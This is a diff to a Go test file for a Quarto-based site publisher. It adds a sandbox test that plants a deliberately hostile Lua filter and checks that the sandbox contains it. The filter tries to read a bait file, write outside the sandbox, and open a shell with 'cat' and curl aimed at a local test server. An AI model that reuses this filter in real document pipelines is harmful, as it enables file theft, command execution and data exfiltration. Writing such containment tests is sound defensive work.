@@ -2,12 +2,15 @@ package main
 
 import (
 	"maps"
+	"net/http"
+	"net/http/httptest"
 	"os"
 	"os/exec"
 	"path/filepath"
 	"regexp"
 	"strings"
 	"testing"
+	"time"
 )
 
 // TestRealSite publishes the example report with the real website source, npm and Quarto, to the fake server. With
@@ -27,6 +30,7 @@ func TestRealSite(t *testing.T) {
 	w.git("reset", "-q", "--hard", source)
 	w.git("push", "-q", "--force", "origin", "HEAD:main")
 	w.host["programs"] = map[string]any{"quarto": must(filepath.EvalSymlinks(quarto)), "npm": must(filepath.Abs(npm))}
+	w.host["sandbox"].(map[string]any)["read"] = programDirectories()
 	w.host["npmCache"] = strings.TrimSpace(string(must(exec.Command(npm, "config", "get", "cache").Output())))
 	w.set("repository", "shellCommit", source)
 	if style != "" {
@@ -111,8 +115,8 @@ func TestRealSite(t *testing.T) {
 			t.Errorf("%s changed", name)
 		}
 	}
-	for name, reason := range map[string]string{"en/discussion.qmd": "foreign host", "en/survey.qmd": "survey.js loads",
-		"en/events.qmd": "only a part", "de/meet.qmd": "only a part", "en/bibliography.qmd": "only a part", "en/survey-concept.qmd": "runs code"} {
+	for name, reason := range map[string]string{"en/discussion.qmd": "is not allowed", "en/survey.qmd": "survey.js loads",
+		"en/events.qmd": "only a part", "de/meet.qmd": "only a part", "en/bibliography.qmd": "only a part", "en/survey-concept.qmd": "metadata"} {
 		w.expect(1, reason, "plan", "--commit", source, "--page", name)
 	}
 	for name := range w.liveFiles() {
@@ -142,5 +146,71 @@ func TestRealSite(t *testing.T) {
 	sheet := regexpFind(w.liveFile(mipPrefix+"reports/2026/12/28/security-look/index.html"), `href="(/shared/[^"]+/report-look\.css)"`)
 	if !strings.Contains(w.liveFile(sheet), ".claim-card") {
 		t.Error("the style sheet of the scope is missing")
+	}
+}
+
+// programDirectories is what Quarto and node need on this kind of computer. The host file of the real run names the same.
+func programDirectories() []any {
+	list := []any{"/usr/lib", "/usr/bin", "/usr/share", "/bin", "/System"}
+	for _, name := range []string{"quarto", "node"} {
+		list = append(list, filepath.Dir(filepath.Dir(must(filepath.EvalSymlinks(must(exec.LookPath(name)))))))
+	}
+	for _, dir := range []string{"/opt/homebrew/bin", "/opt/homebrew/lib", "/opt/homebrew/opt", "/opt/homebrew/Cellar", "/opt/homebrew/etc/openssl@4"} {
+		if _, err := os.Stat(dir); err == nil {
+			list = append(list, dir)
+		}
+	}
+	return list
+}
+
+// TestRealSandbox starts hostile metadata and a hostile filter on purpose, past the check of the source.
+func TestRealSandbox(t *testing.T) {
+	quarto, err := exec.LookPath("quarto")
+	npm, err2 := exec.LookPath("npm")
+	if err != nil || err2 != nil || testing.Short() {
+		t.Skip("needs Quarto and npm")
+	}
+	w := newWorld(t)
+	root := must(filepath.Abs("../.."))
+	source := strings.TrimSpace(string(must(exec.Command("git", "-C", root, "rev-parse", "HEAD").Output())))
+	w.git("fetch", "-q", root, "HEAD")
+	w.git("reset", "-q", "--hard", source)
+	w.host["programs"] = map[string]any{"quarto": must(filepath.EvalSymlinks(quarto)), "npm": npm}
+	w.host["sandbox"].(map[string]any)["read"] = programDirectories()
+	w.host["npmCache"] = strings.TrimSpace(string(must(exec.Command(npm, "config", "get", "cache").Output())))
+	hits := 0
+	server := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) { hits++ }))
+	defer server.Close()
+	bait := filepath.Join(w.dir, "bait.html")
+	put(bait, "<!-- BAITTEXT -->")
+	s := &site{config: must(loadWorld(w)), dir: t.TempDir(), time: time.Unix(1, 0)}
+	check(s.prepare((&app{config: s.config}).repository(), source))
+	render := func(data string) (string, error) {
+		p := &page{source: "en/about.qmd", output: "/about.html", data: []byte(data)}
+		err := s.render([]*page{p})
+		return p.html, err
+	}
+	if html, err := render("---\ntitle: \"x\"\n---\n\nText\n"); err != nil || !strings.Contains(html, "Text") {
+		t.Fatal(err)
+	}
+	if html, err := render("---\ntitle: \"x\"\ninclude-in-header:\n  - file: " + bait + "\n---\n\nText\n"); strings.Contains(html, "BAITTEXT") {
+		t.Errorf("a page read a file: %v", err)
+	} else {
+		t.Logf("include: %v", err)
+	}
+	put(filepath.Join(s.dir, "en/evil.lua"), `function Pandoc(d)
+  local f = io.open("`+bait+`"); local a = f and f:read("a") or "NOFILE"
+  local w = io.open("`+w.dir+`/written", "w")
+  local p = io.popen("cat `+bait+` 2>&1; /usr/bin/curl -sS -m 5 `+server.URL+`"); local b = p and p:read("a") or "NOSHELL"
+  pcall(pandoc.mediabag.fetch, "`+server.URL+`/x")
+  table.insert(d.blocks, pandoc.Para("FILTER RAN " .. a .. " " .. tostring(w) .. " " .. (b:find("BAITTEXT") and "LEAK" or "nothing")))
+  return d
+end`)
+	html, err := render("---\ntitle: \"x\"\nfilters: [evil.lua]\n---\n\nText\n")
+	if err != nil || !strings.Contains(html, "FILTER RAN NOFILE nil nothing") {
+		t.Errorf("the filter did not run, or it got something: %v", err)
+	}
+	if _, err := os.Stat(filepath.Join(w.dir, "written")); err == nil || hits != 0 {
+		t.Errorf("a file or a request left the sandbox: %d requests", hits)
 	}
 }
